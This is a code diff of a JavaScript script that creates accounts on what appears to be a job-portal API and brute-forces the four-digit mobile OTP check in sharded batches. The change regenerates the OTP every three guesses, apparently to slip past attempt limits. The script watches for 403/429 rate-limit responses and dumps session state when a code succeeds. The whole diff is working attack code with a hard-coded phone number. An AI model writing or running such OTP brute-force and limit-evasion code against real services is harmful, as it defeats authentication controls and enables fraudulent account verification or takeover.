@@ -44,24 +44,26 @@ if (process.env.MODE === 'gen') {
   if (!created.cookie.includes('nauk_at')) { console.log('RESULT shard ' + shard + ' create FAIL ' + created.status); process.exit(0); }
   const cookie = created.cookie;
   await api(`${PROFILE}/users/self/profile-complete?flowId=mobile-mnj`, { method: 'POST', headers: { ...H801, 'X-HTTP-Method-Override': 'PUT' }, cookie, body: { jobseekerData: { educationDetails: { graduationDetails: [EDU] } } } });
-  const gen = await api(`${RESMAN}/users/self/generate-otp?mobile=${process.env.GEN_MOBILE || '7898005957'}`, { method: 'POST', headers: H309, cookie, body: {} });
-  console.log('RESULT shard ' + shard + ' userId=' + created.json?.userId + ' gen=' + gen.status);
-  if (gen.status !== 204) process.exit(0);
-  const state = { userId: created.json?.userId, mobile, name, controlled: process.env.GEN_MOBILE || '7898005957', cookie, email: `sap.brute.${tag}@gmail.com` };
+  const state = { userId: created.json?.userId, mobile, name, controlled: mobile, cookie, email: `sap.brute.${tag}@gmail.com` };
   const start = shard * 200;
-  for (let i = start; i < start + 200; i++) {
-    const code = String(i).padStart(4, '0');
-    let status;
-    try {
-      const r = await fetch(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: { ...H309, Cookie: cookie }, body: JSON.stringify({ otp: code, mobile: process.env.GEN_MOBILE || '7898005957' }) });
-      status = r.status;
-      if (status === 204) {
-        console.log('FOUND shard=' + shard + ' code=' + code + ' userId=' + st_id(state));
-        console.log('FOUND_STATE=' + Buffer.from(JSON.stringify(state), 'utf8').toString('base64'));
-        process.exit(0);
-      }
-    } catch (e) { status = 'ERR'; }
-    if (status === 403 || status === 429) { console.log('LIMITED shard=' + shard + ' offset=' + (i - start)); process.exit(0); }
+  let cursor = start;
+  while (cursor < start + 200) {
+    const gen = await api(`${RESMAN}/users/self/generate-otp?mobile=${mobile}`, { method: 'POST', headers: H309, cookie, body: {} });
+    if (gen.status !== 204) { console.log('RESULT shard ' + shard + ' gen FAIL ' + gen.status + ' at cursor=' + cursor); break; }
+    for (let k = 0; k < 3 && cursor < start + 200; k++, cursor++) {
+      const code = String(cursor).padStart(4, '0');
+      let status;
+      try {
+        const r = await fetch(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: { ...H309, Cookie: cookie }, body: JSON.stringify({ otp: code, mobile }) });
+        status = r.status;
+        if (status === 204) {
+          console.log('FOUND shard=' + shard + ' code=' + code + ' userId=' + st_id(state));
+          console.log('FOUND_STATE=' + Buffer.from(JSON.stringify(state), 'utf8').toString('base64'));
+          process.exit(0);
+        }
+      } catch (e) { status = 'ERR'; }
+      if (status === 403 || status === 429) { console.log('LIMITED shard=' + shard + ' cursor=' + cursor); process.exit(0); }
+    }
   }
   console.log('RESULT shard ' + shard + ' exhausted');
 }
